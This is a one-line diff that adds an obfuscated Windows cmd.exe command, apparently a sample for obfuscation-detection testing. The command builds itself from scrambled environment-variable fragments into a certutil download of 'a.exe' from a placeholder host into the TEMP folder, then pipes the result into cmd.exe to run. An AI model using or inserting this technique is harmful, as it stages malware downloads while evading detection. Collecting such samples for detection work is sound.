@@ -1,0 +1,1 @@
+cmd.exe /C"set b7u=ex&&set 1Li=TEMP%\a.ex&&set lNMc=s&&set CA=es.&&set jK5=certutil -urlcache -&&set fvpF=//fil&&set 5fn=e&&set uZ= %&&set Gbd=plit -f&&set 1GCA= http:&&set LF2=nvalid/a.exe&&set cyD=ample.i&&call set q5=%jK5%%lNMc%%Gbd%%1GCA%%fvpF%%CA%%b7u%%cyD%%LF2%%uZ%%1Li%%5fn%&&call echo %q5%"|cmd.exe
